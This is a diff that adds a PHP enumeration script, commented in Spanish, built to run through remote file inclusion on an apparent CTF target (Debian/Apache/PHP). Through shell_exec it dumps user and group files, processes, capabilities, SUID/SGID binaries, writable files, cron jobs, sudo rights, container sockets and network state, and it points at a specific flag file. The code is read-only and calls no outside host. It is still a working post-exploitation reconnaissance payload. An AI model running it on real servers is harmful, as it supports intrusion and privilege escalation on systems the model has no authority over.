@@ -1,0 +1,162 @@
+
+<?php
+/*
+ * ENUMERACION CTF - Debian / Apache / PHP
+ * Ejecución: mediante RFI o desde PHP local.
+ * Solo lectura: no modifica archivos ni servicios.
+ */
+
+@set_time_limit(120);
+@ini_set('display_errors', '0');
+
+header("Content-Type: text/plain; charset=UTF-8");
+
+function section($name) {
+    echo "\n\n";
+    echo str_repeat("=", 75) . "\n";
+    echo "  $name\n";
+    echo str_repeat("=", 75) . "\n";
+}
+
+function run($label, $cmd) {
+    echo "\n--- $label ---\n";
+    $out = @shell_exec(
+        "timeout 10s sh -c " . escapeshellarg($cmd) . " 2>&1"
+    );
+    echo ($out !== null && $out !== '')
+        ? substr($out, 0, 18000)
+        : "[Sin resultados]\n";
+}
+
+// 1. IDENTIDAD Y ENTORNO
+section("1. IDENTIDAD Y ENTORNO");
+
+run("Identidad", "id; whoami; groups");
+run("PHP", "php -v 2>&1; php -i 2>/dev/null | grep -E 'Server API|Loaded Configuration|disable_functions|open_basedir|allow_url_include|allow_url_fopen'");
+run("Directorio actual", "pwd; umask");
+run("Variables relevantes", "env | cut -d= -f1 | sort | grep -Ei 'PATH|HOME|USER|HOST|CONTAINER|DOCKER|INCUS|LXC|FLAG'");
+run("Kernel", "uname -a; cat /etc/os-release");
+
+// 2. USUARIOS Y GRUPOS
+section("2. USUARIOS Y GRUPOS");
+
+run("Usuarios", "cat /etc/passwd");
+run("Grupos", "cat /etc/group");
+run("UID/GID efectivos", "grep -E '^(Uid|Gid|Groups|Cap)' /proc/self/status");
+run("Usuarios con UID >= 1000", "awk -F: '$3>=1000 {print}' /etc/passwd");
+run("Configuración NSS", "cat /etc/nsswitch.conf 2>/dev/null");
+
+// 3. PROCESOS
+section("3. PROCESOS");
+
+run("Árbol de procesos", "ps auxwwf");
+run("Procesos con privilegios", "ps -eo pid,ppid,user,uid,gid,stat,args --sort=uid");
+run("PID 1", "cat /proc/1/status; tr '\\0' ' ' </proc/1/cmdline; echo");
+run("Apache", "ps -ef | grep '[a]pache2'");
+run("Procesos PHP", "ps -ef | grep -Ei '[p]hp|[a]pache'");
+run("Namespaces", "ls -l /proc/1/ns /proc/self/ns 2>&1");
+
+// 4. CAPACIDADES Y SEGURIDAD
+section("4. CAPACIDADES Y SEGURIDAD");
+
+run("Capacidades propias", "grep -E '^(CapInh|CapPrm|CapEff|CapBnd|CapAmb|NoNewPrivs|Seccomp)' /proc/self/status");
+run("Capacidades PID 1", "grep -E '^(CapInh|CapPrm|CapEff|CapBnd|CapAmb|NoNewPrivs|Seccomp)' /proc/1/status");
+run("getcap", "command -v getcap && getcap -r / 2>/dev/null");
+run("SUID y SGID del sistema", "find / -xdev -type f \\( -perm -4000 -o -perm -2000 \\) -ls 2>/dev/null");
+run("SUID/SGID en /opt y /var", "find /opt /var /tmp /home -type f \\( -perm -4000 -o -perm -2000 \\) -ls 2>/dev/null");
+run("ACL de ubicaciones relevantes", "command -v getfacl && getfacl -p /flag /flag/* /opt/src /opt/src/execme.sh /var/www/html/img 2>/dev/null");
+
+// 5. FLAG Y PERMISOS
+section("5. FLAG Y PERMISOS");
+
+run("Directorio de flag", "ls -lad /flag /flag/* 2>&1");
+run("Metadatos de la flag objetivo", "stat /flag/bbbbbf7beab6cef50e861fdbbe4cc2d4/flag.txt 2>&1");
+run("Permisos de toda la ruta", "namei -l /flag/bbbbbf7beab6cef50e861fdbbe4cc2d4/flag.txt 2>&1");
+run("ACL de la flag", "command -v getfacl && getfacl -p /flag/bbbbbf7beab6cef50e861fdbbe4cc2d4/flag.txt 2>&1");
+run("Enlaces relacionados", "find /flag /tmp /var/tmp /var/www /opt -type l -ls 2>/dev/null");
+run("Otros archivos llamados flag", "find / -xdev -type f -iname '*flag*' -ls 2>/dev/null");
+
+// 6. ARCHIVOS Y DIRECTORIOS MODIFICABLES
+section("6. ARCHIVOS MODIFICABLES");
+
+run("Scripts de /opt", "find /opt -type f -maxdepth 5 -ls 2>/dev/null");
+run("Scripts modificables en /opt", "find /opt -type f -writable -ls 2>/dev/null");
+run("Archivos modificables en /etc", "find /etc -type f -writable -ls 2>/dev/null");
+run("Archivos modificables en /var", "find /var -type f -writable -ls 2>/dev/null");
+run("Directorios modificables", "find /opt /etc /var /home /tmp -type d -writable -ls 2>/dev/null");
+run("Scripts de arranque", "find /etc/init.d /etc/rc*.d /etc/systemd /opt -type f -maxdepth 5 -ls 2>/dev/null");
+
+// 7. ENTRYPOINT Y SCRIPTS DEL RETO
+section("7. ENTRYPOINT Y SCRIPTS");
+
+run("execme.sh", "ls -la /opt/src/execme.sh; stat /opt/src/execme.sh; lsattr /opt/src/execme.sh 2>&1; cat /opt/src/execme.sh");
+run("lalala.sh", "ls -la /opt/src/lalala.sh; stat /opt/src/lalala.sh; cat /opt/src/lalala.sh");
+run("Otros archivos de /opt/src", "ls -laR /opt/src 2>&1");
+run("Referencias a execme y flag", "grep -RInE 'execme|RANDDIR|/flag/|lalala' /opt /etc /var/www 2>/dev/null");
+
+// 8. CRON Y PLANIFICADORES
+section("8. TAREAS PROGRAMADAS");
+
+run("Crontab del sistema", "cat /etc/crontab 2>/dev/null");
+run("Cron.d", "ls -la /etc/cron.d; cat /etc/cron.d/* 2>/dev/null");
+run("Cron periódicos", "ls -laR /etc/cron.hourly /etc/cron.daily /etc/cron.weekly /etc/cron.monthly 2>/dev/null");
+run("Spool cron", "ls -laR /var/spool/cron /var/spool/cron/crontabs 2>/dev/null");
+run("Timers systemd", "systemctl list-timers --all 2>&1");
+
+// 9. SUDO Y POLÍTICAS
+section("9. SUDO Y POLÍTICAS");
+
+run("Sudo disponible", "command -v sudo");
+run("Permisos sudo", "sudo -n -l 2>&1");
+run("Sudoers", "ls -la /etc/sudoers /etc/sudoers.d 2>&1");
+run("Polkit", "command -v pkexec; ls -la /usr/bin/pkexec 2>&1");
+
+// 10. APACHE Y PHP
+section("10. APACHE Y PHP");
+
+run("Configuración Apache", "grep -RInE '^[[:space:]]*(User|Group|Include|LoadModule|DocumentRoot|ScriptAlias)' /etc/apache2 2>/dev/null");
+run("Módulos Apache", "apache2ctl -M 2>&1");
+run("Configuración PHP", "php -i 2>/dev/null | grep -Ei 'Loaded Configuration|Scan this dir|allow_url|open_basedir|disable_functions|user_ini'");
+run("Configuraciones PHP", "find /etc/php -type f -maxdepth 6 -ls 2>/dev/null");
+run("Archivos web", "find /var/www -maxdepth 5 -type f -ls 2>/dev/null");
+run("Directorios web", "ls -lad /var/www /var/www/html /var/www/html/* /var/www/html/img 2>&1");
+
+// 11. RED Y SERVICIOS LOCALES
+section("11. RED Y SERVICIOS");
+
+run("Interfaces", "ip addr 2>&1");
+run("Rutas", "ip route 2>&1");
+run("Sockets TCP", "cat /proc/net/tcp /proc/net/tcp6 2>/dev/null");
+run("Sockets UDP", "cat /proc/net/udp /proc/net/udp6 2>/dev/null");
+run("Sockets UNIX", "cat /proc/net/unix 2>/dev/null");
+run("Sockets y listeners", "command -v ss && ss -lntup 2>&1");
+run("Archivos socket", "find /run /var/run /tmp -type s -ls 2>/dev/null");
+
+// 12. CONTENEDOR Y MONTAJES
+section("12. CONTENEDOR Y MONTAJES");
+
+run("Cgroups", "cat /proc/self/cgroup; cat /proc/1/cgroup");
+run("Montajes", "cat /proc/mounts");
+run("Mountinfo", "cat /proc/1/mountinfo");
+run("Dispositivos", "ls -la /dev");
+run("Herramientas de contenedor", "command -v docker podman incus lxc containerd runc crictl");
+run("Sockets de runtime", "ls -la /run /var/run /run/containerd /var/run/docker.sock /run/docker.sock 2>&1");
+
+// 13. ARCHIVOS TEMPORALES Y CONFIGURACIONES
+section("13. TEMPORALES Y CONFIGURACIONES");
+
+run("Temporales", "ls -la /tmp /var/tmp /dev/shm");
+run("Archivos ocultos relevantes", "find /root /home /opt /var/www -maxdepth 4 -name '.*' -ls 2>/dev/null");
+run("Configuraciones de inicio", "find /etc -maxdepth 3 -type f \\( -iname '*profile*' -o -iname '*bash*' -o -iname '*init*' \\) -ls 2>/dev/null");
+run("Librerías precargadas", "cat /etc/ld.so.preload 2>&1");
+run("PATH", "echo \"$PATH\"");
+
+// 14. RESULTADO FINAL
+section("14. RESUMEN");
+
+echo "Enumeración terminada.\n";
+echo "Identidad de ejecución: ";
+echo trim(shell_exec("id 2>&1"));
+echo "\nFlag objetivo: /flag/bbbbbf7beab6cef50e861fdbbe4cc2d4/flag.txt\n";
+echo "No se han modificado archivos ni servicios.\n";
+?>
